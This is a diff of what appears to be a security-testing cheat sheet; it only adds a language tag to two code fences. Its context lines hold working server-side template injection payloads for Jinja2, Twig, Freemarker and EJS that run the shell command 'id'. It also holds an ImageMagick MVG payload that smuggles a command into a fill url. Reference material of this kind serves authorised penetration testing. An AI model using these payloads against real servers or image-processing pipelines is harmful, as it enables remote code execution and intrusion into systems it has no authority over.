@@ -121,7 +121,7 @@ Jinja2/Twig/Blade/Freemarker/Velocity/Thymeleaf/EJS/Handlebars/Pug
 
 **Minimal Probes**
 
-```
+```text
 Jinja2: {{7*7}} → {{cycler.__init__.__globals__['os'].popen('id').read()}}
 Twig: {{7*7}} → {{_self.env.registerUndefinedFilterCallback('system')}}{{_self.env.getFilter('id')}}
 Freemarker: ${7*7} → <#assign ex="freemarker.template.utility.Execute"?new()>${ ex("id") }
@@ -161,7 +161,7 @@ EJS: <%= global.process.mainModule.require('child_process').execSync('id') %>
 
 - policy.xml may limit delegates; still test legacy vectors
 
-```
+```text
 push graphic-context
 fill 'url(https://x.tld/a"|id>/tmp/o")'
 pop graphic-context
